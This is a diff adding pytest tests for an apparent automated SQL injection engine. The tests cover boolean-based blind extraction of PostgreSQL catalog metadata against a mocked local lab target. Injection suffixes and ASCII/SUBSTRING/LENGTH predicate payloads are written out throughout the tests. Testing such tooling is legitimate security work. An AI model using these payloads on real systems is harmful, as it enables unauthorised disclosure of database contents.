@@ -1415,6 +1415,7 @@ def test_postgresql_catalog_enumerator_uses_adapter_expressions_and_strict_decod
     }
     expressions = []
     scalar_alphabets = []
+    scalar_range_flags = []
     verification_predicates = []
 
     def fake_generic(url, parameter, selected, context, request, report, baseline,
@@ -1425,10 +1426,11 @@ def test_postgresql_catalog_enumerator_uses_adapter_expressions_and_strict_decod
 
         def scalar(
             expression, max_length, length_function, substring_function,
-            *, character_alphabet=None,
+            *, character_alphabet=None, verify_printable_range=True,
         ):
             expressions.append(expression)
             scalar_alphabets.append(character_alphabet)
+            scalar_range_flags.append(verify_printable_range)
             if "FROM pg_database" in expression:
                 return values["databases"]
             if "FROM pg_namespace" in expression:
@@ -1461,6 +1463,7 @@ def test_postgresql_catalog_enumerator_uses_adapter_expressions_and_strict_decod
         else None
     )
     assert scalar_alphabets == [expected_alphabet]
+    assert scalar_range_flags == [False]
     # Non-database operations first verify that the requested database is the
     # current connection database, then verify the recovered catalog scalar.
     expected_predicates = 1 if operation == "databases" else 2
@@ -2039,3 +2042,279 @@ def test_boolean_scalar_hex_alphabet_reduces_character_predicates():
     # Four controls, four length-search requests, and five binary-search
     # predicates per character. Full-scalar equality is checked by the caller.
     assert len(requests) == 4 + 4 + (len(value) * 5)
+
+
+@pytest.mark.parametrize("alphabet", [
+    123,
+    "",
+    "a",
+    "aa",
+    "ab\n",
+    "abé",
+    "ab\x00",
+    "".join(chr(code) for code in range(32, 97)),
+])
+def test_boolean_scalar_rejects_invalid_character_alphabets(alphabet):
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+    from swarm.engines.sql.engine import _generic_boolean_scalar_extractor
+
+    url = "http://127.0.0.1/item.php?id=1"
+    baseline_body = b"TRUE"
+    false_body = b"FALSE"
+    calls = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        calls.append(payload)
+        if payload.endswith("' AND '1'='1"):
+            return response(candidate, baseline_body)
+        if payload.endswith("' AND '1'='2"):
+            return response(candidate, false_body)
+        pytest.fail("Invalid alphabet must be rejected before scalar predicates.")
+
+    _predicate, scalar = _generic_boolean_scalar_extractor(
+        url, "id", "1", classify_parameter_context("id", "1"),
+        request, lambda *args, **kwargs: None, response(url, baseline_body),
+        "' AND '1'='1", "' AND '1'='2",
+    )
+    with pytest.raises(ValueError, match="character alphabet is invalid"):
+        scalar("'x'", 10, "LENGTH", "SUBSTRING", character_alphabet=alphabet)
+    assert len(calls) == 4
+
+
+def _postgresql_catalog_request(raw_value, *, corrupt_character_search=False):
+    """Build a realistic Boolean oracle request handler for a catalog scalar."""
+    import re
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+
+    # The catalog expressions wrap native SQL results in COALESCE(..., '').
+    value = "" if raw_value is None else raw_value
+    true_body = b"<html>record found</html>"
+    false_body = b"<html>no record</html>"
+    calls = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        calls.append(payload)
+        if payload.endswith("' AND '1'='1"):
+            return response(candidate, true_body)
+        if payload.endswith("' AND '1'='2"):
+            return response(candidate, false_body)
+        match = re.search(r"' AND \((.*)\)-- $", payload)
+        assert match, payload
+        predicate = match.group(1)
+        if predicate == "current_database() = E'swarm_lab'":
+            result = True
+        else:
+            length_match = re.fullmatch(
+                r"LENGTH\(COALESCE\(\(.*\),''\)\)>(\d+)", predicate
+            )
+            char_match = re.fullmatch(
+                r"ASCII\(SUBSTRING\(\(.*\),(\d+),1\)\)>(\d+)", predicate
+            )
+            equality_match = re.fullmatch(
+                r"COALESCE\(\(.*\),''\) = '(.*)'", predicate
+            )
+            if length_match:
+                result = len(value) > int(length_match.group(1))
+            elif char_match:
+                position, threshold = map(int, char_match.groups())
+                if corrupt_character_search:
+                    result = False
+                else:
+                    code = ord(value[position - 1]) if position <= len(value) else 0
+                    result = code > threshold
+            elif equality_match:
+                result = value == equality_match.group(1)
+            else:
+                raise AssertionError(f"Unexpected catalog predicate: {predicate}")
+        return response(candidate, true_body if result else false_body)
+
+    return request, calls, true_body
+
+
+@pytest.mark.parametrize(
+    ("operation", "kwargs", "raw_value", "expected_column"),
+    [
+        ("databases", {}, "61,62", None),
+        ("schemas", {"database_name": "swarm_lab"}, "7075626c6963", None),
+        ("tables", {"database_name": "swarm_lab", "schema_name": "public"}, "61", None),
+        (
+            "columns",
+            {"database_name": "swarm_lab", "schema_name": "public", "table_name": "articles"},
+            "6964:bigint", (("id", "bigint"),),
+        ),
+    ],
+)
+def test_postgresql_catalog_real_extractor_uses_restricted_or_verified_requests(
+    operation, kwargs, raw_value, expected_column,
+):
+    from swarm.engines.sql.engine import enumerate_postgresql_metadata
+
+    url = "http://127.0.0.1/item.php?id=1"
+    request, calls, true_body = _postgresql_catalog_request(raw_value)
+    result = enumerate_postgresql_metadata(
+        url, "id", request, operation=operation,
+        baseline=response(url, true_body),
+        boolean_true_suffix="' AND '1'='1",
+        boolean_false_suffix="' AND '1'='2",
+        **kwargs,
+    )
+    if operation == "columns":
+        assert result.columns == expected_column
+    else:
+        field = {"databases": "schemas", "schemas": "schemas", "tables": "tables"}[operation]
+        expected = {
+            "61,62": ("a", "b"),
+            "7075626c6963": ("public",),
+            "61": ("a",),
+        }[raw_value]
+        assert getattr(result, field) == expected
+    # Every scalar predicate is sent once; exact full-scalar equality is sent
+    # twice for repeatable verification.
+    assert sum("COALESCE((" in call and ") = '" in call for call in calls) == 2
+    if operation in {"databases", "schemas", "tables"}:
+        assert not any("<32 OR" in call or "NOT BETWEEN" in call for call in calls)
+        assert all(
+            not ("ASCII(SUBSTRING" in call and ">79" in call) for call in calls
+        )
+    else:
+        # Column metadata keeps general printable-ASCII extraction but skips
+        # the redundant per-character range probe because the exact recovered
+        # value is verified below.
+        assert not any("<32 OR" in call or "NOT BETWEEN" in call for call in calls)
+
+
+def test_postgresql_catalog_exact_request_counts_for_hex_alphabet():
+    from swarm.engines.sql.engine import enumerate_postgresql_metadata
+
+    url = "http://127.0.0.1/item.php?id=1"
+    raw_value = "61,62"
+    request, calls, true_body = _postgresql_catalog_request(raw_value)
+    result = enumerate_postgresql_metadata(
+        url, "id", request, operation="databases",
+        baseline=response(url, true_body),
+        boolean_true_suffix="' AND '1'='1",
+        boolean_false_suffix="' AND '1'='2",
+    )
+    assert result.schemas == ("a", "b")
+    # Four oracle controls + eight length-search predicates + 21 restricted
+    # alphabet character predicates + two exact-value verification requests.
+    assert len(calls) == 35
+
+
+def test_postgresql_catalog_rejects_incorrect_extraction_by_exact_scalar_verification():
+    from swarm.engines.sql.engine import enumerate_postgresql_metadata
+
+    url = "http://127.0.0.1/item.php?id=1"
+    raw_value = "61"
+    request, calls, true_body = _postgresql_catalog_request(
+        raw_value, corrupt_character_search=True,
+    )
+    with pytest.raises(ValueError, match="failed repeatable value verification"):
+        enumerate_postgresql_metadata(
+            url, "id", request, operation="databases",
+            baseline=response(url, true_body),
+            boolean_true_suffix="' AND '1'='1",
+            boolean_false_suffix="' AND '1'='2",
+        )
+    # Corrupted per-character searches reconstruct ',,'; exact full-value
+    # verification runs twice against the real '61' value and rejects it.
+    assert len(calls) == 24
+    assert sum("COALESCE((" in call and "= ',,'" in call for call in calls) == 2
+
+
+@pytest.mark.parametrize(
+    ("operation", "kwargs", "expected_calls"),
+    [
+        ("databases", {}, 14),
+        ("schemas", {"database_name": "swarm_lab"}, 16),
+        ("tables", {"database_name": "swarm_lab", "schema_name": "public"}, 16),
+        (
+            "columns",
+            {"database_name": "swarm_lab", "schema_name": "public", "table_name": "articles"},
+            16,
+        ),
+    ],
+)
+def test_postgresql_catalog_empty_result_verifies_empty_scalar_and_decodes_empty(
+    operation, kwargs, expected_calls,
+):
+    from swarm.engines.sql.engine import enumerate_postgresql_metadata
+
+    url = "http://127.0.0.1/item.php?id=1"
+    request, calls, true_body = _postgresql_catalog_request("")
+    result = enumerate_postgresql_metadata(
+        url, "id", request, operation=operation,
+        baseline=response(url, true_body),
+        boolean_true_suffix="' AND '1'='1",
+        boolean_false_suffix="' AND '1'='2",
+        **kwargs,
+    )
+    assert result.schemas == ()
+    assert result.tables == ()
+    assert result.columns == ()
+    assert len(calls) == expected_calls
+
+
+def test_boolean_scalar_full_value_verification_skips_redundant_printable_guard():
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+    from swarm.engines.sql.engine import _generic_boolean_scalar_extractor
+
+    url = "http://127.0.0.1/item.php?id=1"
+    value = "a:1"
+    true_body = b"TRUE"
+    false_body = b"FALSE"
+    calls = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        calls.append(payload)
+        if payload.endswith("' AND '1'='1"):
+            return response(candidate, true_body)
+        if payload.endswith("' AND '1'='2"):
+            return response(candidate, false_body)
+        match = __import__("re").search(r" AND \((.*)\)-- $", payload)
+        assert match, payload
+        predicate = match.group(1)
+        length_match = __import__("re").fullmatch(
+            r"LENGTH\(COALESCE\(\('a:1'\),''\)\)>(\d+)", predicate
+        )
+        char_match = __import__("re").fullmatch(
+            r"ASCII\(SUBSTRING\(\('a:1'\),(\d+),1\)\)>(\d+)", predicate
+        )
+        if length_match:
+            matched = len(value) > int(length_match.group(1))
+        elif char_match:
+            position, threshold = map(int, char_match.groups())
+            matched = ord(value[position - 1]) > threshold
+        else:
+            raise AssertionError(f"Unexpected scalar predicate: {predicate}")
+        return response(candidate, true_body if matched else false_body)
+
+    _predicate, scalar = _generic_boolean_scalar_extractor(
+        url, "id", "1", classify_parameter_context("id", "1"),
+        request, lambda *args, **kwargs: None, response(url, true_body),
+        "' AND '1'='1", "' AND '1'='2",
+    )
+    assert scalar(
+        "'a:1'", 10, "LENGTH", "SUBSTRING", verify_printable_range=False,
+    ) == value
+    assert len(calls) == 4 + 4 + 18
+    assert not any("<32 OR" in call or "NOT BETWEEN" in call for call in calls)
+
+def test_postgresql_catalog_null_column_result_verifies_empty_and_decodes_empty():
+    from swarm.engines.sql.engine import enumerate_postgresql_metadata
+
+    url = "http://127.0.0.1/item.php?id=1"
+    request, calls, true_body = _postgresql_catalog_request(None)
+    result = enumerate_postgresql_metadata(
+        url, "id", request, operation="columns",
+        database_name="swarm_lab", schema_name="public", table_name="articles",
+        baseline=response(url, true_body),
+        boolean_true_suffix="' AND '1'='1",
+        boolean_false_suffix="' AND '1'='2",
+    )
+    assert result.columns == ()
+    assert sum("COALESCE((" in call and "= ''" in call for call in calls) == 2
+    assert len(calls) == 16
